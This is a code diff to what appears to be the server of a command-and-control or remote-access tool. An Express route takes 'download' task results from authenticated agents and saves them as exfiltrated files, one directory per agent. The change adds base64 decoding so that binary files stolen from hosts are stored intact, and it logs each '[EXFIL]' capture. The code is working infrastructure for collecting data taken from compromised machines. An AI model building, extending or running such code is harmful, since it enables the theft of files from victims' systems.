@@ -30,7 +30,8 @@ router.post('/', verifyAgentKey, (req, res) => {
     if (task && (task.type === 'download' || task.type === 'download_url') && finalOutput && !error) {
       if (!finalOutput.startsWith('FILE_EXFILTRATED:')) {
         try {
-          const EXFIL_DIR = path.join(__dirname, '../../exfiltrated_files');
+const { getExfilDir } = require('../config/paths');
+          const EXFIL_DIR = getExfilDir();
           const agentDir = path.join(EXFIL_DIR, agentId);
           if (!fs.existsSync(agentDir)) fs.mkdirSync(agentDir, { recursive: true });
 
@@ -40,7 +41,12 @@ router.post('/', verifyAgentKey, (req, res) => {
           const filename = path.basename(targetPath).replace(/[^a-z0-9._-]/gi, '_') || 'file.bin';
 
           const savePath = path.join(agentDir, `${Date.now()}_${filename}`);
-          fs.writeFileSync(savePath, finalOutput, 'utf8');
+          if (finalOutput.startsWith('FILE_BASE64:')) {
+            const b64 = finalOutput.slice('FILE_BASE64:'.length);
+            fs.writeFileSync(savePath, Buffer.from(b64, 'base64'));
+          } else {
+            fs.writeFileSync(savePath, finalOutput, 'utf8');
+          }
           finalOutput = `FILE_EXFILTRATED:${savePath}`;
           console.log(`[EXFIL] Auto-persisted download result for ${agentId.slice(0, 8)}... -> ${savePath}`);
         } catch (exErr) {
